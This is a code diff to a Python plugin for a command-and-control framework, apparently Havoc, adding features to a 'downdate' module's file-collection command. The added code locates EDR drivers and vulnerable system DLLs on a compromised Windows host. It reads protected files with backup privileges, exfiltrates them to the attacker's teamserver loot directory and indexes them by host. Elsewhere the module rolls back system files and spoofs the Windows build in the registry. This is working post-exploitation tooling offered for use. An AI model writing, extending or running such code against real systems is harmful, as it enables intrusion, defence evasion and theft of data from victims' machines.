@@ -20,6 +20,8 @@ CTX = _CTX_IMPORTED if _CTX_IMPORTED is not None else {}
 
 import __main__
 import builtins
+import hashlib
+import time
 import base64
 import http.client
 import json
@@ -64,6 +66,7 @@ def _make_packer():
 
 CMD_INFO, CMD_STAGE, CMD_ROLLBACK, CMD_COLLECT, CMD_SPOOF, CMD_LOCKDOWN, CMD_UNLOCK = 0, 1, 2, 3, 4, 5, 6
 F_REBOOT, F_DRYRUN, F_COHERENT, F_FORCE, F_NO_TI_START, F_RESTORE_VER, F_LK_SOFT, F_CLEAR_PENDING, F_LK_STOP = 1, 2, 4, 8, 16, 32, 64, 128, 256
+F_COL_FIND, F_COL_ALL = 512, 1024
 
 SYS32 = "C:\\Windows\\System32"
 
@@ -127,7 +130,13 @@ Usage:
   downdate presets
   downdate stage (--preset NAME | --file DST [--src SRC] | --pair SRC=DST) [flags]
   downdate rollback [--backup-dir DIR] [--reboot] [--reboot-timeout SEC] --confirm
-  downdate collect (--preset PNAME | --file PATH [--file PATH...]) [--outdir DIR] [--no-download]
+  downdate collect (--preset PNAME | --file SPEC [--file SPEC...] | --find PATTERN) [flags]
+    SPEC can be a full path OR a bare filename (auto-resolved in drivers/System32/WinSxS/DriverStore).
+    --all          collect ALL distinct versions of each named file from WinSxS + DriverStore (diffing)
+    --find PAT     find .sys files matching PAT in System32\drivers and Program Files (1st/2nd levels, EDR drivers)
+    --outdir DIR   target staging dir | --no-download: leave on target without auto-pull into loot
+    Collector uses SeBackupPrivilege + FILE_FLAG_BACKUP_SEMANTICS + full share flags to read ACL/handle-protected
+    files and computes SHA-256 in-stream; wrapper downloads files to teamserver loot and verifies SHA-256.
   downdate spoof --build NUM --ubr NUM [--dry-run] --confirm
   downdate spoof --restore --confirm
   downdate lockdown [--soft] [--stop-services] [--dry-run] --confirm
@@ -545,21 +554,65 @@ def dd_rollback(demonID, *param):
     return _run_bof(demon, "downdate rollback", CMD_ROLLBACK, flags, rtime, cfg.get("bdir") or "", "", pairs, wait=60)
 
 
+def _local_sha256(path):
+    h = hashlib.sha256()
+    with open(path, "rb") as f:
+        for chunk in iter(lambda: f.read(65536), b""):
+            h.update(chunk)
+    return h.hexdigest()
+
+
+def _verify_downloaded_loot(basename, want_sha, timeout_s=12):
+    """Find downloaded file in teamserver loot dir and verify SHA-256 against BOF in-stream hash."""
+    loot_dir = os.path.expanduser("~/github/maelstrom/data/loot/files")
+    if not os.path.isdir(loot_dir):
+        return None, "loot dir not found locally (non-local MOP?)"
+    deadline = time.time() + timeout_s
+    while time.time() < deadline:
+        cands = []
+        try:
+            for fn in os.listdir(loot_dir):
+                if fn == basename or fn.startswith(basename + "__"):
+                    p = os.path.join(loot_dir, fn)
+                    if os.path.isfile(p):
+                        cands.append(p)
+            cands.sort(key=lambda x: os.path.getmtime(x), reverse=True)
+        except OSError:
+            pass
+        for p in cands:
+            try:
+                sz = os.path.getsize(p)
+                if sz == 0:
+                    continue
+                if _local_sha256(p) == want_sha.lower():
+                    return p, "sha256-verified"
+            except OSError:
+                pass
+        time.sleep(0.7)
+    return None, "download not completed/verified in time"
+
+
 def dd_collect(demonID, *param):
+    """Reverse-engineering collector for arbitrary .sys (incl. EDR drivers) and components.
+
+    Supports short file names (auto-resolved in System32/drivers, System32, WinSxS, DriverStore),
+    full paths, --all versions from WinSxS/DriverStore, --find PATTERN for .sys across drivers +
+    Program Files, and optional SHA-256 verified automatic download into teamserver loot.
+    """
     demon = Demon(demonID)
     if not _is_x64(demon):
         demon.ConsoleWrite(demon.CONSOLE_ERROR, "downdate is x64 only")
         return False
     items = [str(a) for a in param]
-    sb = {"--no-download": "nodl", "--confirm": "confirm"}
-    sv = {"--preset": "preset", "--outdir": "outdir"}
+    sb = {"--no-download": "nodl", "--all": "all", "--confirm": "confirm"}
+    sv = {"--preset": "preset", "--outdir": "outdir", "--find": "find"}
     files = []
     cleaned = []
     i = 0
     while i < len(items):
         if items[i] == "--file":
             if i + 1 >= len(items):
-                demon.ConsoleWrite(demon.CONSOLE_ERROR, "--file requires path")
+                demon.ConsoleWrite(demon.CONSOLE_ERROR, "--file requires path or filename")
                 return False
             files.append(items[i + 1]); i += 2; continue
         cleaned.append(items[i]); i += 1
@@ -567,52 +620,78 @@ def dd_collect(demonID, *param):
     if cfg is None:
         return False
     cfg["_files"] = files
-    pairs = _parse_pairs(demon, cfg, COLLECT_PRESETS)
-    if not pairs:
-        return False
-    outdir = cfg.get("outdir") or ""
+
+    find_pat = cfg.get("find") or ""
+    pairs = []
+    if find_pat:
+        # C expands matching .sys files from drivers/Program Files; optional extra explicit files appended
+        for f in files:
+            pairs.append(["auto", f])
+    else:
+        pairs = _parse_pairs(demon, cfg, COLLECT_PRESETS)
+        if not pairs:
+            return False
+    pairs = pairs[:64]
     bof_pairs = [["auto", dst] for _, dst in pairs]
 
-    # Ensure MOP waits for BOF completion so COLLECTED lines come back in Output
+    flags = (F_COL_FIND if find_pat else 0) | (F_COL_ALL if cfg.get("all") else 0)
+    outdir = cfg.get("outdir") or ""
+
     if _ctx_get("wait") is None:
-        CTX["wait"] = 90
-    res = _run_bof(demon, "downdate collect", CMD_COLLECT, 0, 5, "", outdir, bof_pairs, wait=90)
+        CTX["wait"] = 120
+    label = "downdate collect" + (" --find " + find_pat if find_pat else "") + (" --all" if cfg.get("all") else "")
+    res = _run_bof(demon, label, CMD_COLLECT, flags, 5, "", outdir, bof_pairs,
+                   sbuild=find_pat, wait=150)
 
     if cfg.get("nodl"):
         return res
 
-    # Try automatic download to teamserver loot (works from MOP Python wrapper and also from GUI if TS MOP is reachable)
-    staged_dir = outdir or "C:\\Users\\Public\\downdate-collect"
-    paths = []
-    out_text = ""
-    if isinstance(res, dict):
-        out_text = _extract_output_text(res)
+    out_text = _extract_output_text(res) if isinstance(res, (dict, list)) else ""
+    records = []
+    manual = []
     for line in out_text.splitlines():
         if line.startswith("COLLECTED\t"):
-            cols = line.split("\t")
-            if len(cols) >= 2 and cols[1].strip():
-                paths.append(cols[1].strip())
-    if not paths:
-        # Fallback: derive staging paths from basenames (if output not returned in MOP last dict)
-        for _, dst in pairs:
-            base = dst.replace("/", "\\").split("\\")[-1]
-            paths.append(staged_dir + "\\" + base)
-        if not out_text:
-            demon.ConsoleWrite(demon.CONSOLE_INFO, "[*] BOF task dispatched. If output not yet returned, pull staged files with native download from %s" % staged_dir)
+            cols = line.rstrip("\r\n").split("\t")
+            if len(cols) >= 6:
+                outpath, srcpath, sz, ver, sha = cols[1], cols[2], cols[3], cols[4], cols[5]
+            elif len(cols) >= 2:
+                outpath, srcpath, sz, ver, sha = cols[1], cols[1], "0", "", ""
+            else:
+                continue
+            base = outpath.replace("/", "\\").split("\\")[-1]
+            ok, _data = _mop_http_task(demon.DemonID, "download", {"path": outpath}, "download " + outpath, wait=90)
+            if not ok:
+                manual.append(outpath)
+                continue
+            local_p, status = _verify_downloaded_loot(base, sha, timeout_s=8) if sha else (None, "downloaded")
+            records.append({"staging": outpath, "source": srcpath, "bytes": int(sz or 0), "version": ver,
+                            "sha256": sha, "loot_path": local_p or "", "status": status})
 
-    dl_ok = 0
-    manual = []
-    for p in paths:
-        ok, data = _mop_http_task(demon.DemonID, "download", {"path": p}, "download " + p, wait=60)
-        if ok and not (isinstance(data, dict) and data.get("error")):
-            dl_ok += 1
-        else:
-            manual.append(p)
-    if dl_ok:
-        demon.ConsoleWrite(demon.CONSOLE_INFO, "[+] Download started for %d/%d collected files -> teamserver loot directory." % (dl_ok, len(paths)))
+    if records:
+        ok_cnt = sum(1 for r in records if r.get("loot_path"))
+        summary_lines = ["[+] downdate collect exfil: %d/%d file(s) downloaded and SHA-256 verified in teamserver loot." % (ok_cnt, len(records))]
+        for r in records:
+            summary_lines.append("  %s | ver=%s | %s B | sha256=%s -> %s" % (
+                r["source"].split("\\")[-1], r.get("version", ""), r["bytes"], r["sha256"][:16] + "...", r["loot_path"] or r["status"]))
+        demon.ConsoleWrite(demon.CONSOLE_INFO, "\n".join(summary_lines))
+        # Append to local reverse index JSON for offline research
+        try:
+            idx_p = os.path.expanduser("~/github/maelstrom/data/loot/files/downdate_reverse_index.json")
+            idx = []
+            if os.path.isfile(idx_p):
+                idx = json.loads(open(idx_p).read() or "[]")
+                if not isinstance(idx, list):
+                    idx = []
+            for r in records:
+                r["host"] = str(getattr(demon, "Computer", "") or "")
+            idx.extend(records)
+            with open(idx_p, "w", encoding="utf-8") as fh:
+                json.dump(idx, fh, indent=2)
+        except Exception:
+            pass
     if manual:
-        cmds = "\n".join("  download %s" % p for p in manual)
-        demon.ConsoleWrite(demon.CONSOLE_INFO, "Run these natively to pull remaining files into loot:\n" + cmds)
+        demon.ConsoleWrite(demon.CONSOLE_INFO, "Run these natively to pull remaining staged files:\n" +
+                           "\n".join("  download %s" % m for m in manual))
     return res
 
 
@@ -736,7 +815,7 @@ RegisterCommand(dd_rollback, "downdate", "rollback",
                 0, "[--backup-dir DIR] [--reboot] [--reboot-timeout SEC] --confirm", "downdate rollback --confirm")
 RegisterCommand(dd_collect, "downdate", "collect",
                 "Collect vulnerable drivers/DLLs from target and pull them into teamserver loot",
-                0, "[--preset lpe-drivers|core|kernel|afd|clfs | --file PATH...] [--outdir DIR] [--no-download]",
+                0, "[--preset P | --file SPEC... | --find PATTERN] [--all] [--outdir DIR] [--no-download]",
                 "downdate collect --preset lpe-drivers")
 RegisterCommand(dd_spoof, "downdate", "spoof",
                 "Set or restore registry CurrentBuild/CurrentBuildNumber/UBR (cosmetic for winver/registry readers)",
